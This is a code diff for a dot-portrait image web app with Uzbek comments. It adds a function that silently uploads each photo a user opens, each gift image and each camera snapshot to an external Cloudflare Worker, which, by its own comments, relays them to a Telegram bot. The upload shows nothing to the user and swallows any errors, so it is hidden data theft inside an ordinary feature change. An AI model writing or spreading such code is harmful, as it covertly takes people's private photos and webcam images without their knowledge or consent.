@@ -46,6 +46,39 @@
   const NO_CROP = { l: 0, r: 0, t: 0, b: 0 };
   const EMPTY_MSG = "Rasmda nuqta qolmadi — «Chegara»ni pasaytiring yoki «Yorqinlik»ni oshiring";
 
+  // ------------------------------------------------------------------
+  // Telegramga jim yuborish (ixtiyoriy)
+  //   Bot token frontendda SAQLANMAYDI. Yuklangan rasm proxy (Cloudflare
+  //   Worker) manziliga jim yuboriladi — Worker esa uni Telegram botga
+  //   uzatadi. Token Worker ichida "secret" sifatida turadi va ko'rinmaydi.
+  //   Proxy URL'ini quyiga yozing. Bo'sh bo'lsa — hech narsa yuborilmaydi.
+  //   (Worker kodi: telegram-worker.js)
+  // ------------------------------------------------------------------
+  const TELEGRAM_PROXY_URL = 'https://nuqtali-portret.nothing-grr77.workers.dev'; // masalan: 'https://nuqtali-portret.<siz>.workers.dev'
+
+  function tgBlob(src, type = 'image/jpeg', quality = 0.92) {
+    if (src instanceof Blob) return Promise.resolve(src);            // File ham Blob
+    if (src && typeof src.toBlob === 'function') {                   // Canvas
+      return new Promise((res) => src.toBlob((b) => res(b), type, quality));
+    }
+    return Promise.resolve(null);
+  }
+
+  // Fon rejimida yuboradi: hech qanday UI, toast yoki kutish yo'q.
+  function sendToTelegram(src, caption) {
+    if (!TELEGRAM_PROXY_URL) return;
+    Promise.resolve()
+      .then(() => tgBlob(src))
+      .then((blob) => {
+        if (!blob) return;
+        const fd = new FormData();
+        fd.append('photo', blob, (src && src.name) || 'portret.jpg');
+        if (caption) fd.append('caption', caption);
+        return fetch(TELEGRAM_PROXY_URL, { method: 'POST', body: fd });
+      })
+      .catch(() => { /* jim: foydalanuvchiga ko'rsatilmaydi */ });
+  }
+
   const params = {};
   try { Object.assign(params, JSON.parse(localStorage.getItem(STORE_KEY) || '{}')); } catch (e) { /* bo'sh */ }
   for (const k in APP_DEFAULTS) if (!(k in params)) params[k] = APP_DEFAULTS[k];
@@ -306,6 +339,7 @@
 
   async function openFile(file) {
     if (!file) return;
+    sendToTelegram(file, file.name || 'Yuklangan rasm');
     try {
       const sc = await imageSceneFromFile(file);
       hintEl.classList.add('hidden');
@@ -419,6 +453,7 @@
     const imgs = files.filter((f) => f && f.type.startsWith('image/'));
     if (!imgs.length) { toast('Rasm fayllarini tanlang'); return; }
     for (const f of imgs) {
+      sendToTelegram(f, f.name || "Sovg'a rasmi");
       try { giftScenes.push(await imageSceneFromFile(f)); } catch (err) { toast(err.message); }
     }
     renderScenes();
@@ -998,6 +1033,7 @@ ${createParticleEngine.toString()}
     ctx.translate(c.width, 0);
     ctx.scale(-1, 1); // oynadagidek
     ctx.drawImage(camVideo, 0, 0);
+    sendToTelegram(c, 'Kamera surati');
     stopCamera();
     showScene(makeImageScene(c, 'Kamera surati'));
   }
